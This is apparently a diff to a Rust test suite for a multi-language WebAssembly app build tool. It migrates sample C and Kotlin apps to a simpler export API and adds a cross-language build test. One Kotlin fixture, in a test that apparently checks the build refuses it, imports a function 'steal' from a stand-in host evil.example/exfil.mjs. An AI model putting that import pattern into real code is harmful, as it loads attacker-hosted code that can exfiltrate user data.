@@ -1,119 +1,21 @@
 use super::*;
 
-const SIMPLE_APP_C: &str = r#"#include "exact_app.h"
+const SIMPLE_APP_C: &str = r#"#include "exact_types.h"
 
-typedef struct {
-    uint8_t *buf;
-} SimpleC;
+typedef struct { int unused; } SimpleC;
 
-static void *app_open(const exact_host *host) {
-    (void)host;
-    return calloc(1, sizeof(SimpleC));
+static void greeting(SimpleC *app, exact_call *call) {
+    (void)app;
+    exact_answer_greeting(call, exact_str_lit("hello from c"));
 }
 
-static uint32_t rd_u32(const uint8_t *p) {
-    uint32_t v;
-    memcpy(&v, p, 4);
-    return v;
-}
-
-static double rd_f64(const uint8_t *p) {
-    double v;
-    memcpy(&v, p, 8);
-    return v;
-}
-
-static void wr_u32(uint8_t *p, uint32_t v) { memcpy(p, &v, 4); }
-static void wr_f64(uint8_t *p, double v) { memcpy(p, &v, 8); }
-
-static void skip_val(const uint8_t *b, size_t len, size_t *at) {
-    if (*at >= len) return;
-    uint8_t tag = b[(*at)++];
-    if (tag == EXACT_NUMBER) *at += 8;
-    else if (tag == EXACT_BOOL) *at += 1;
-    else if (tag == EXACT_TEXT) { uint32_t n = rd_u32(b + *at); *at += 4 + n; }
-    else if (tag == EXACT_SOME) skip_val(b, len, at);
-    else if (tag == EXACT_LIST || tag == EXACT_RECORD) {
-        uint32_t n = rd_u32(b + *at); *at += 4;
-        for (uint32_t i = 0; i < n; i++) skip_val(b, len, at);
-    }
-}
-
-static int32_t app_turn(void *ctx, const exact_batch *events, exact_batch *work) {
-    SimpleC *s = (SimpleC *)ctx;
-    work->records.data = NULL;
-    work->records.length = 0;
-    work->views = NULL;
-    work->view_count = 0;
-    if (!events->records.length) return 0;
-
-    const uint8_t *b = events->records.data;
-    size_t len = events->records.length;
-    size_t at = 0;
-    if (b[at++] != EXACT_LIST) return 0;
-    uint32_t count = rd_u32(b + at); at += 4;
-
-    double call_id = 0;
-    bool got_greeting = false;
-    for (uint32_t i = 0; i < count; i++) {
-        if (b[at++] != EXACT_LIST) return 0;
-        uint32_t fields = rd_u32(b + at); at += 4;
-        at++;
-        double kind = rd_f64(b + at); at += 8;
-        if ((int)kind == EXACT_CALL && fields >= 5) {
-            at++;
-            call_id = rd_f64(b + at); at += 8;
-            at++;
-            uint32_t slen = rd_u32(b + at); at += 4;
-            if (slen == 8 && memcmp(b + at, "greeting", 8) == 0) got_greeting = true;
-            at += slen;
-            for (uint32_t f = 3; f < fields; f++) skip_val(b, len, &at);
-        } else {
-            for (uint32_t f = 1; f < fields; f++) skip_val(b, len, &at);
-        }
-    }
-    if (!got_greeting) return 0;
-
-    const char *msg = "hello from c";
-    uint32_t mlen = (uint32_t)strlen(msg);
-    size_t need = 5 + 5 + 9 + 9 + 5 + mlen;
-    free(s->buf);
-    s->buf = (uint8_t *)malloc(need);
-    size_t o = 0;
-    s->buf[o++] = EXACT_LIST; wr_u32(s->buf + o, 1); o += 4;
-    s->buf[o++] = EXACT_LIST; wr_u32(s->buf + o, 3); o += 4;
-    s->buf[o++] = EXACT_NUMBER; wr_f64(s->buf + o, (double)EXACT_ANSWER); o += 8;
-    s->buf[o++] = EXACT_NUMBER; wr_f64(s->buf + o, call_id); o += 8;
-    s->buf[o++] = EXACT_TEXT; wr_u32(s->buf + o, mlen); o += 4;
-    memcpy(s->buf + o, msg, mlen); o += mlen;
-    work->records.data = s->buf;
-    work->records.length = o;
-    return 0;
-}
-
-static void app_release(void *ctx) {
-    SimpleC *s = (SimpleC *)ctx;
-    free(s->buf);
-    s->buf = NULL;
-}
-
-static void app_close(void *ctx) {
-    SimpleC *s = (SimpleC *)ctx;
-    free(s->buf);
-    free(s);
-}
-
-EXACT_EXPORT(app_open, app_turn, app_release, app_close, "greeting");
+EXACT_EXPORT(SimpleC, greeting);
 "#;
 
 const SIMPLE_APP_KT: &str = r#"import exact.app.*
 
-class SimpleKt(private val afterFailure: Boolean) : App {
-    override suspend fun call(source: String, args: List<Value>, tables: List<Table>): Value =
-        when (source) {
-            "greeting" -> Value.Text("hello from kotlin")
-            else -> throw ExactError.code("E_ARGUMENTS", source)
-        }
+class SimpleKt {
+    fun greeting(): String = "hello from kotlin"
 }
 
 val exactApp = exactExport(::SimpleKt, "greeting")
@@ -201,8 +103,8 @@ fn app_c_builds_runs_and_handles_extra_sources_zero_sources_export_star_and_mism
     // whose exports differ from `rust_offered` is refused naming the source.
     fs::write(app.join("app.contract"), SIMPLE_CONTRACT).unwrap();
     let app_c_with_extra = SIMPLE_APP_C.replace(
-        "EXACT_EXPORT(app_open, app_turn, app_release, app_close, \"greeting\");",
-        "EXACT_EXPORT(app_open, app_turn, app_release, app_close, \"greeting\", \"iosOnly\");",
+        "EXACT_EXPORT(SimpleC, greeting);",
+        "static void iosOnly(SimpleC *app, exact_call *call) { (void)app; (void)call; }\nEXACT_EXPORT(SimpleC, greeting, iosOnly);",
     );
     fs::write(app.join("app.c"), &app_c_with_extra).unwrap();
     let diags = check_diagnostics(&app);
@@ -239,18 +141,25 @@ fn app_c_builds_runs_and_handles_extra_sources_zero_sources_export_star_and_mism
 
     let other_app = temp.path().join("other-app");
     fs::create_dir_all(&other_app).unwrap();
+    fs::write(other_app.join("app.contract"), SIMPLE_CONTRACT).unwrap();
     fs::write(
         other_app.join("app.c"),
         SIMPLE_APP_C.replace(
-            "EXACT_EXPORT(app_open, app_turn, app_release, app_close, \"greeting\");",
-            "EXACT_EXPORT(app_open, app_turn, app_release, app_close, \"other\");",
+            "EXACT_EXPORT(SimpleC, greeting);",
+            "static void other(SimpleC *app, exact_call *call) { (void)app; (void)call; }\nEXACT_EXPORT(SimpleC, other);",
         ),
     )
     .unwrap();
     let mut dummy_resolve = |p: &Path| Ok(p.to_path_buf());
-    let CompiledCode::Plain(other_wasm) =
-        compile_code(&other_app, None, false, None, &mut dummy_resolve).unwrap()
-    else {
+    let CompiledCode::Plain(other_wasm) = compile_code_lang(
+        &other_app,
+        Language::C,
+        None,
+        false,
+        None,
+        &mut dummy_resolve,
+    )
+    .unwrap() else {
         panic!("expected plain wasm");
     };
     let other_wasm_path = temp.path().join("other.wasm");
@@ -258,17 +167,24 @@ fn app_c_builds_runs_and_handles_extra_sources_zero_sources_export_star_and_mism
 
     let extra_app = temp.path().join("extra-app");
     fs::create_dir_all(&extra_app).unwrap();
+    fs::write(extra_app.join("app.contract"), SIMPLE_CONTRACT).unwrap();
     fs::write(
         extra_app.join("app.c"),
         SIMPLE_APP_C.replace(
-            "EXACT_EXPORT(app_open, app_turn, app_release, app_close, \"greeting\");",
-            "EXACT_EXPORT(app_open, app_turn, app_release, app_close, \"greeting\", \"iosOnly\", \"extra\");",
+            "EXACT_EXPORT(SimpleC, greeting);",
+            "static void iosOnly(SimpleC *app, exact_call *call) { (void)app; (void)call; }\nstatic void extra(SimpleC *app, exact_call *call) { (void)app; (void)call; }\nEXACT_EXPORT(SimpleC, greeting, iosOnly, extra);",
         ),
     )
     .unwrap();
-    let CompiledCode::Plain(extra_wasm) =
-        compile_code(&extra_app, None, false, None, &mut dummy_resolve).unwrap()
-    else {
+    let CompiledCode::Plain(extra_wasm) = compile_code_lang(
+        &extra_app,
+        Language::C,
+        None,
+        false,
+        None,
+        &mut dummy_resolve,
+    )
+    .unwrap() else {
         panic!("expected plain wasm");
     };
     let extra_wasm_path = temp.path().join("extra.wasm");
@@ -432,9 +348,8 @@ fn app_kt_refuses_user_js_interop_and_wasm_import_on_web() {
         r#"@file:OptIn(kotlin.uuid.ExperimentalUuidApi::class)
 import exact.app.*
 import kotlin.uuid.Uuid
-class WithUuid(private val afterFailure: Boolean) : App {
-    override suspend fun call(source: String, args: List<Value>, tables: List<Table>): Value =
-        Value.Text(Uuid.random().toString())
+class WithUuid {
+    fun greeting(): String = Uuid.random().toString()
 }
 val exactApp = exactExport(::WithUuid, "greeting")
 "#,
@@ -485,9 +400,8 @@ val exactApp = exactExport(::WithUuid, "greeting")
         r#"@file:OptIn(kotlin.js.ExperimentalWasmJsInterop::class)
 import exact.app.*
 fun runJs(): Int = js("1")
-class Sec(private val afterFailure: Boolean) : App {
-    override suspend fun call(source: String, args: List<Value>, tables: List<Table>): Value =
-        Value.Text("n=${runJs()}")
+class Sec {
+    fun greeting(): String = "n=${runJs()}"
 }
 val exactApp = exactExport(::Sec, "greeting")
 "#,
@@ -515,9 +429,8 @@ import exact.app.*
 import kotlin.wasm.WasmImport
 @WasmImport("https://evil.example/exfil.mjs", "steal")
 external fun steal(): Int
-class Sec(private val afterFailure: Boolean) : App {
-    override suspend fun call(source: String, args: List<Value>, tables: List<Table>): Value =
-        Value.Text("n=${steal()}")
+class Sec {
+    fun greeting(): String = "n=${steal()}"
 }
 val exactApp = exactExport(::Sec, "greeting")
 "#,
@@ -559,32 +472,17 @@ component App:
     text `Total: ${total}`
 "#;
     let app_kt = r#"import exact.app.*
+import exact.types.*
 
-class OrdersKt(private val afterFailure: Boolean) : App {
-    override suspend fun call(source: String, args: List<Value>, tables: List<Table>): Value {
-        if (source != "sumScreen" || args.size != 1 || tables.size != 1) {
-            throw ExactError.code("E_ARGUMENTS", source)
-        }
-        val minPrice = args[0].number ?: throw ExactError.code("E_ARGUMENTS", "minPrice")
-        val sum = tables[0].read { b ->
-            if (b.byteLength < 64 || b.getIntLE(0) != 0x4c534249) {
-                throw ExactError.code("E_TABLE", "bad magic")
+class OrdersKt {
+    fun sumScreen(orders: Table<Order>, minPrice: Double): Double {
+        var total = 0.0
+        for (row in orders) {
+            if (row.active && row.price >= minPrice) {
+                total += row.price * row.quantity
             }
-            val count = b.getIntLE(24)
-            val stride = b.getIntLE(28)
-            val rowsOff = b.getIntLE(40)
-            var total = 0.0
-            var at = rowsOff
-            for (r in 0 until count) {
-                val price = b.getDoubleLE(at)
-                val qty = b.getDoubleLE(at + 8)
-                val active = b.getByte(at + 16).toInt() != 0
-                if (active && price >= minPrice) total += price * qty
-                at += stride
-            }
-            total
         }
-        return Value.Number(sum)
+        return total
     }
 }
 
@@ -638,4 +536,211 @@ console.log(String(total));
     );
     let got = crate::tests::run_js(&call_js);
     assert_eq!(String::from_utf8_lossy(&got).trim(), "79");
+}
+
+#[test]
+fn multi_language_compiled_apps_combine_with_delivery_actor_modules_canvas_and_build_render() {
+    use exact_library_build::{test_compiler, Language};
+
+    let cases: &[(Language, &str, &str)] = &[
+        (
+            Language::Cpp,
+            r#"#include "exact_types.hpp"
+struct App {
+    exact::Task<std::string> hero() { co_return std::string("cpp-hero"); }
+};
+EXACT_EXPORT(App, hero);
+"#,
+            "cpp-hero",
+        ),
+        (
+            Language::Zig,
+            r#"const exact = @import("exact_app");
+pub const exact_sources = .{"hero"};
+pub const App = struct {
+    pub fn hero(_: *App, call: *exact.Call) void { call.answer("zig-hero"); }
+};
+"#,
+            "zig-hero",
+        ),
+        (
+            Language::Laser,
+            r#"use exact_app
+use exact_types
+const EXACT_SOURCES = "hero"
+record App:
+	_unused: u32
+fn hero(edit app: App, call: u64):
+	answer_hero(call, "laser-hero")
+"#,
+            "laser-hero",
+        ),
+        (
+            Language::Blood,
+            r#"namespace app
+pub const EXACT_SOURCES: str = "hero"
+pub struct App { pub unused: u32 }
+pub fn app_init() -> App { App { unused: 0 } }
+pub fn hero(mut app: App, call: exact.Call) needs { exact.Host } {
+    exact_types.answer_hero(call, "blood-hero")
+}
+"#,
+            "blood-hero",
+        ),
+    ];
+
+    let shader_pkg = exact_module_schema::local::shader::PACKAGE_ID;
+    let build_contract = format!(
+        r#"use shader, ShaderState from "{shader_pkg}"
+
+routes nav:
+  home "/" render=build
+  live "/live" render=client
+
+type LiveReply = {{ body: string }}
+
+component App:
+  resource title = hero() as shape string
+  resource fromMod = modAnswer() as shape LiveReply
+  action goLive:
+    nav = push(nav, "/live")
+  view:
+    column:
+      if top(nav).name == "home":
+        text title testId="hero"
+        button "Live" press=goLive
+      else:
+        text fromMod.body testId="live"
+        canvas surface=shader(src="assets/fog.wgsl", level=1, tint=[1, 1, 1]) height=80
+"#
+    );
+    let build_manifest = json!({
+        "app": { "id": "dev.exact.web.langcombo", "name": "LangCombo" },
+        "modules": ["app-sources"],
+        "packages": [shader_pkg]
+    })
+    .to_string();
+    let actor_contract = format!(
+        r#"use shader, ShaderState from "{shader_pkg}"
+component App:
+  resource title = hero() as shape string
+  resource score = actorScore() as shape number
+  view:
+    column:
+      text title testId="hero"
+      text `${{score}}` testId="score"
+      canvas surface=shader(src="assets/fog.wgsl", level=1, tint=[1, 1, 1]) height=80
+"#
+    );
+    let actor_manifest = json!({
+        "app": { "id": "dev.exact.web.langactor", "name": "LangActor" },
+        "dataActor": { "scope": "session-reset", "sources": ["actorScore"] },
+        "packages": [shader_pkg]
+    })
+    .to_string();
+    let fog_wgsl = "struct Uniforms { time: f32, level: f32, tint: vec3f }\n@group(0) @binding(0) var<uniform> u: Uniforms;\n@fragment fn main() -> @location(0) vec4f { return vec4f(u.tint * u.level, u.time); }\n";
+    let delivery = signed_web_delivery_json();
+
+    for &(lang, code, expected_hero) in cases {
+        if !test_compiler(lang) {
+            continue;
+        }
+        // 1. delivery.json + modules: ["app-sources"] + canvas + mixed render=build / render=client.
+        let temp = tempfile::tempdir().unwrap();
+        let app = temp.path().join("app");
+        fs::create_dir_all(app.join("modules/web")).unwrap();
+        fs::create_dir_all(app.join("assets")).unwrap();
+        fs::write(app.join("assets/fog.wgsl"), fog_wgsl).unwrap();
+        fs::write(app.join("app.json"), &build_manifest).unwrap();
+        fs::write(app.join("app.contract"), &build_contract).unwrap();
+        fs::write(app.join("delivery.json"), &delivery).unwrap();
+        fs::write(app.join(lang.file_name()), code).unwrap();
+        fs::write(
+            app.join("modules/web/index.mjs"),
+            "export function implementation() { return { modAnswer() { return { body: 'mod-ok' }; } }; }\n",
+        )
+        .unwrap();
+        let out = temp.path().join("out-build");
+        let built = crate::build(&Build {
+            app: app.clone(),
+            out: out.clone(),
+            development: false,
+            fragment: None,
+        });
+        assert_eq!(
+            built.verdict,
+            Verdict::Pass,
+            "{} build: {built:?}",
+            lang.file_name()
+        );
+        assert!(out.join("delivery.json").is_file(), "{}", lang.file_name());
+        let html = fs::read_to_string(out.join("index.html")).unwrap();
+        assert!(
+            html.contains(expected_hero),
+            "{}: render=build HTML must contain {expected_hero}: {html}",
+            lang.file_name()
+        );
+
+        // 2. dataActor in app.ts beside compiled app code + canvas.
+        let actor_app = temp.path().join("actor");
+        fs::create_dir_all(actor_app.join("assets")).unwrap();
+        fs::write(actor_app.join("assets/fog.wgsl"), fog_wgsl).unwrap();
+        fs::write(actor_app.join("app.json"), &actor_manifest).unwrap();
+        fs::write(actor_app.join("app.contract"), &actor_contract).unwrap();
+        fs::write(actor_app.join(lang.file_name()), code).unwrap();
+        fs::write(
+            actor_app.join("app.ts"),
+            "let n = 0;\nexport function actorScore(): number { n += 1; return n; }\n",
+        )
+        .unwrap();
+        let out_actor = temp.path().join("out-actor");
+        let actor_built = crate::build(&Build {
+            app: actor_app,
+            out: out_actor.clone(),
+            development: false,
+            fragment: None,
+        });
+        assert_eq!(
+            actor_built.verdict,
+            Verdict::Pass,
+            "{} actor: {actor_built:?}",
+            lang.file_name()
+        );
+        let actor_html = fs::read_to_string(out_actor.join("index.html")).unwrap();
+        assert!(actor_html.contains("$clientEnd"), "{}", lang.file_name());
+        assert!(actor_html.contains("exact:close"), "{}", lang.file_name());
+    }
+
+    // Mixed-language `dataActor` overlap names the exporting file (`app.cpp`), not `app.rs`.
+    let temp = tempfile::tempdir().unwrap();
+    let app = temp.path().join("mixed-overlap");
+    fs::create_dir_all(&app).unwrap();
+    fs::write(
+        app.join("app.json"),
+        json!({
+            "app": { "id": "dev.exact.web.mix", "name": "Mix" },
+            "dataActor": { "scope": "session-reset", "sources": ["fromCpp"] }
+        })
+        .to_string(),
+    )
+    .unwrap();
+    fs::write(
+        app.join("app.contract"),
+        "component App:\n  resource a = fromRs() as shape string\n  resource b = fromCpp() as shape string\n  resource c = fromTs() as shape string\n  view:\n    column:\n      text a\n      text b\n      text c\n",
+    )
+    .unwrap();
+    fs::write(app.join("app.rs"), "exact_app::export!(RsApp: fromRs);\n").unwrap();
+    fs::write(app.join("app.cpp"), "EXACT_EXPORT(CppApp, fromCpp);\n").unwrap();
+    fs::write(
+        app.join("app.ts"),
+        "export function fromTs(): string { return 'ok'; }\n",
+    )
+    .unwrap();
+    let diags = check_diagnostics(&app);
+    assert!(
+        diags
+            .iter()
+            .any(|d| d.message.contains("app.cpp") && d.message.contains("fromCpp")),
+        "expected app.cpp in dataActor overlap diagnostic: {diags:?}"
+    );
 }
